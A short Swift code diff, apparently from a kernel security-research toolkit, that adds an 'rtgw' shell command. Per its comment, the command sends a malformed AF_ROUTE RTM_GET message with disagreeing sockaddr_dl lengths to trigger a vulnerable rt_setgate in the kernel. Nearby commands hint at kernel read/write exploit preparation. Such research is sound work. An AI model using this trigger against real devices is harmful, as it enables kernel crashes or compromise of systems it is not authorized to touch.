@@ -849,6 +849,7 @@ final class BuiltinShell: ShellLike {
         case "id": out = cmdID()
         case "apfsrep": out = cmdApfsRep(args: Array(parts.dropFirst()))
         case "apfsuc": out = cmdApfsUC(args: Array(parts.dropFirst()))
+        case "rtgw": out = cmdRtGw(args: Array(parts.dropFirst()))
         case "krwprep": out = cmdKRWPrep(args: Array(parts.dropFirst()))
         case "whoami": out = pwName(getuid()) + "\n"
         case "spawnprobe": out = cmdSpawnProbe(args: Array(parts.dropFirst()))
@@ -1144,6 +1145,19 @@ final class BuiltinShell: ShellLike {
         let reason = args.count > 0 ? (UInt16(args[0]) ?? 15) : 15
         var out = [CChar](repeating: 0, count: 768)
         _ = apfsuc_run(reason, &out, out.count)
+        return String(cString: out)
+    }
+
+    /// rtgw [alen] [nlen] — write an AF_ROUTE RTM_GET carrying a sockaddr_dl
+    /// whose lengths disagree; traps a vulnerable rt_setgate (brk #0x5519).
+    private func cmdRtGw(args: [String]) -> String {
+        let alen = args.count > 0 ? (Int32(args[0]) ?? 6) : 6
+        let nlen = args.count > 1 ? (Int32(args[1]) ?? 0) : 0
+        let mtype = args.count > 2 ? (Int32(args[2]) ?? 4) : 4
+        let addrs = args.count > 3 ? (Int32(args[3]) ?? 3) : 3
+        var out = [CChar](repeating: 0, count: 256)
+        let st = args.count > 4 ? (Int32(args[4]) ?? 3) : 3
+        _ = rtgw_run(alen, nlen, mtype, addrs, st, &out, out.count)
         return String(cString: out)
     }
 
